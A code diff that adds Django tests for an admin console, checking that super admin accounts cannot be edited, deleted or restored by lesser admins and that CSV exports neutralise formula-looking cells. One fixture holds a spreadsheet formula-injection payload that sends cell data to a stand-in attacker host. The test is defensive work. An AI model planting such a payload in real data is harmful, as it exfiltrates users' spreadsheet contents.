@@ -898,3 +898,152 @@ class ProfileTests(TestCase):
         self.user.refresh_from_db()
         self.assertFalse(self.user.is_superuser)
         self.assertEqual(self.user.username, "profile-officer")
+
+
+class SuperAdminAccountTests(TestCase):
+    """Nobody but a super admin changes a super admin's account, and nobody
+    sets a super admin's password for them."""
+
+    @classmethod
+    def setUpTestData(cls):
+        cls.boss = User.objects.create_superuser("owner", "owner@example.test", "Owner-pw-5521")
+        cls.office = holder_of("Office admin", "office-admin")
+
+    def setUp(self):
+        self.client.force_login(self.office)
+        self.staff = registry.get("staff")
+
+    def assertPasswordKept(self):
+        self.boss.refresh_from_db()
+        self.assertTrue(self.boss.check_password("Owner-pw-5521"))
+
+    def test_nobody_sets_a_super_admins_password(self):
+        other = User.objects.create_superuser("second", "second@example.test", "Second-pw-7731")
+        new = {"new_password1": "Taken-pw-9931", "new_password2": "Taken-pw-9931"}
+        for who in (self.office, other):
+            self.client.force_login(who)
+            response = self.client.post(reverse("console:staff_password", args=[self.boss.pk]), new)
+            self.assertEqual(response.status_code, 403)
+        self.assertPasswordKept()
+
+    def test_the_set_password_button_is_not_offered(self):
+        self.client.force_login(User.objects.create_superuser("second", "s@example.test", "Second-pw-7731"))
+        response = self.client.get(self.staff.edit_url(self.boss.pk))
+        self.assertNotContains(response, reverse("console:staff_password", args=[self.boss.pk]))
+
+    def test_an_office_admin_cannot_change_a_super_admins_address(self):
+        response = self.client.get(self.staff.edit_url(self.boss.pk))
+        self.assertRedirects(response, self.staff.view_url(self.boss.pk))
+        response = self.client.post(self.staff.edit_url(self.boss.pk), {
+            "username": "owner", "email": "taken@example.test", "role": str(roles.VIEWER),
+            "is_active": "on",
+        })
+        self.assertEqual(response.status_code, 403)
+        self.boss.refresh_from_db()
+        self.assertEqual(self.boss.email, "owner@example.test")
+
+    def test_an_office_admin_cannot_delete_a_super_admin(self):
+        self.assertEqual(self.client.get(self.staff.delete_url(self.boss.pk)).status_code, 403)
+        self.assertEqual(self.client.post(self.staff.delete_url(self.boss.pk)).status_code, 403)
+        self.assertTrue(User.objects.filter(pk=self.boss.pk).exists())
+
+    def test_the_read_only_page_shows_no_password_hash(self):
+        response = self.client.get(self.staff.view_url(self.boss.pk))
+        self.assertEqual(response.status_code, 200)
+        self.assertNotContains(response, self.boss.password.split("$")[-1])
+
+    def test_an_old_version_cannot_put_back_an_old_password(self):
+        from . import revisions
+        from .models import Revision
+
+        revisions.record(self.boss, note="saved")
+        kept = Revision.objects.filter(model_label="auth.user", object_id=str(self.boss.pk)).first()
+        self.assertNotIn("password", kept.data)
+
+        self.boss.set_password("Owner-pw-6642")
+        self.boss.save()
+        # An office admin may not restore it at all.
+        response = self.client.post(reverse("console:restore", args=["staff", self.boss.pk, kept.pk]))
+        self.assertEqual(response.status_code, 403)
+        # A super admin may, and the password stays the one set last.
+        self.client.force_login(self.boss)
+        self.client.post(reverse("console:restore", args=["staff", self.boss.pk, kept.pk]))
+        self.boss.refresh_from_db()
+        self.assertTrue(self.boss.check_password("Owner-pw-6642"))
+        self.assertTrue(self.boss.is_superuser)
+
+    def test_the_office_admin_still_manages_other_staff(self):
+        target = make_user("helper", roles.EDITOR)
+        response = self.client.post(
+            reverse("console:staff_password", args=[target.pk]),
+            {"new_password1": "Helper-pw-9931", "new_password2": "Helper-pw-9931"},
+        )
+        self.assertEqual(response.status_code, 302)
+        target.refresh_from_db()
+        self.assertTrue(target.check_password("Helper-pw-9931"))
+
+
+class TrashAccessTests(TestCase):
+    """The trash shows and puts back only what the person may delete."""
+
+    def setUp(self):
+        self.boss = User.objects.create_superuser("owner", "owner@example.test", "Owner-pw-5521")
+        self.client.force_login(self.boss)
+        gone = make_user("left", roles.ADMINISTRATOR)
+        self.client.post(registry.get("staff").delete_url(gone.pk))
+        from .models import Revision
+        self.copy = Revision.objects.get(note="deleted", object_label="left")
+
+    def test_a_publisher_neither_sees_nor_restores_a_staff_account(self):
+        self.client.force_login(make_user("web-editor", roles.PUBLISHER))
+        self.assertNotContains(self.client.get(reverse("console:trash")),
+                               reverse("console:trash_restore", args=[self.copy.pk]))
+        response = self.client.post(reverse("console:trash_restore", args=[self.copy.pk]))
+        self.assertEqual(response.status_code, 403)
+        self.assertFalse(User.objects.filter(username="left").exists())
+
+    def test_a_super_admin_still_can(self):
+        self.assertContains(self.client.get(reverse("console:trash")),
+                            reverse("console:trash_restore", args=[self.copy.pk]))
+        self.client.post(reverse("console:trash_restore", args=[self.copy.pk]))
+        back = User.objects.get(username="left")
+        self.assertFalse(back.has_usable_password(), "a restored account needs a new password")
+
+    def test_an_office_admin_cannot_bring_back_a_super_admin(self):
+        other = User.objects.create_superuser("second", "second@example.test", "Second-pw-7731")
+        self.client.post(registry.get("staff").delete_url(other.pk))
+        from .models import Revision
+        copy = Revision.objects.get(note="deleted", object_label="second")
+        self.client.force_login(holder_of("Office admin", "office-admin"))
+        self.assertNotContains(self.client.get(reverse("console:trash")),
+                               reverse("console:trash_restore", args=[copy.pk]))
+        self.assertEqual(self.client.post(reverse("console:trash_restore", args=[copy.pk])).status_code, 403)
+
+
+class ExportFormulaTests(TestCase):
+    """A cell typed by a visitor opens in a spreadsheet as words, not a formula."""
+
+    def test_formula_looking_text_is_neutralised(self):
+        from apps.website.models import Enquiry
+
+        Enquiry.objects.create(
+            name='=HYPERLINK("https://attacker.example/?d="&C2,"Open")',
+            email="visitor@example.test", message="@SUM(1+1)",
+        )
+        self.client.force_login(User.objects.create_superuser("owner", "o@example.test", "Owner-pw-5521"))
+        text = self.client.get(registry.get("enquiries").url() + "export.csv").content.decode()
+        self.assertIn("'=HYPERLINK", text)
+        self.assertIn("'@SUM", text)
+        self.assertNotIn(',"=HYPERLINK', text)
+
+    def test_numbers_stay_numbers(self):
+        from .views.files import ModuleExportView
+
+        class Row:
+            longitude = -1.5
+            count = -3
+            name = "-3 people"
+
+        self.assertEqual(ModuleExportView.value(Row(), "longitude"), "-1.5")
+        self.assertEqual(ModuleExportView.value(Row(), "count"), "-3")
+        self.assertEqual(ModuleExportView.value(Row(), "name"), "'-3 people")
